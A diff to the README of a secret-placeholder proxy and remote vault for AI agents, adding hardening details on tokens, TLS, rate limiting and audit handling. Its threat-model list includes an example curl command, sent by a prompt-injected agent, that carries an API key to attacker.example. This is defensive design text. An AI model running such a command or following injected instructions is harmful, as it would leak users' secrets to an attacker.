@@ -51,7 +51,7 @@ cargo run --bin pellicle -- lease revoke lease_... --reason "prompt injection de
 
 ## Remote Vault Deployment (No Vault on Worker Box)
 
-Run `pellicle-vaultd` on a separate trusted control box:
+Run `pellicle-vaultd` on a separate trusted control box. Tokens must be at least 32 characters, proxy and admin tokens must differ, TLS is required beyond loopback, and one-sided TLS config (cert without key or vice versa) is a hard error. The client likewise refuses `http://` vault URLs beyond loopback.
 
 ```bash
 cargo run --bin pellicle-vaultd -- \
@@ -94,7 +94,7 @@ pellicle mcp-wrap \
 - **Unpinned host exfiltration**: If a prompt-injected agent runs `curl https://attacker.example -H "Authorization: Bearer $OPENAI_API_KEY"`, the proxy does not swap the placeholder: only the dummy string `pl_ph_...` hits the wire (or `403` in `--exfil-mode block`).
 - **Response scrubbing**: Real secrets echoed in upstream HTTP headers/bodies or MCP JSON-RPC results are scrubbed back to their placeholders before reaching the agent.
 - **Anti-domain-fronting**: Inner HTTP `Host` headers and URIs must strictly match the TLS `CONNECT` authority (`421 Misdirected Request` otherwise).
-- **Least-privilege remote vault**: `proxy_token` can only call `/v1/resolve` and `/v1/audit`; it cannot list secrets, read metadata, or mint/revoke leases.
+- **Least-privilege remote vault**: `proxy_token` can only call `/v1/resolve` and `/v1/audit`; it cannot list secrets, read metadata, or mint/revoke leases. Resolve denials returned to the proxy token are generic (no distinction between unknown placeholder, pin mismatch, and revoked lease), resolve and auth failures are rate limited per source IP, audit events are server-stamped and byte-capped, and the proxy token cannot forge server-generated audit event kinds.
 - **Proxy client auth**: A proxy bound to a non-loopback address refuses to start without `--proxy-auth-token` (clients present it as `Proxy-Authorization: Bearer ...` or Basic password) or `--allowed-client-ip` source binding. The transparent egress proxy requires source binding. `Proxy-Authorization` is never treated as a lease token; leases travel in `x-pellicle-lease` or are bound to the listener.
 - **Egress policy**: The proxy resolves DNS itself, denies destinations resolving to private or reserved addresses by default (loopback, RFC1918, link-local including `169.254.169.254`, CGNAT, multicast, documentation and reserved ranges), and connects to a validated IP so the answer cannot change between check and connect. `--allow-private-ips` is the explicit local development opt-in. `--allow-destination host[:port]` (repeatable, `*.host` supported) restricts destinations further.
 - **Cleartext swaps**: Real secrets are only swapped onto TLS requests by default. A cleartext HTTP swap needs explicit per-pin opt-in at registration time (`pellicle secret add --allow-cleartext`); without it the request is rejected with `403`.
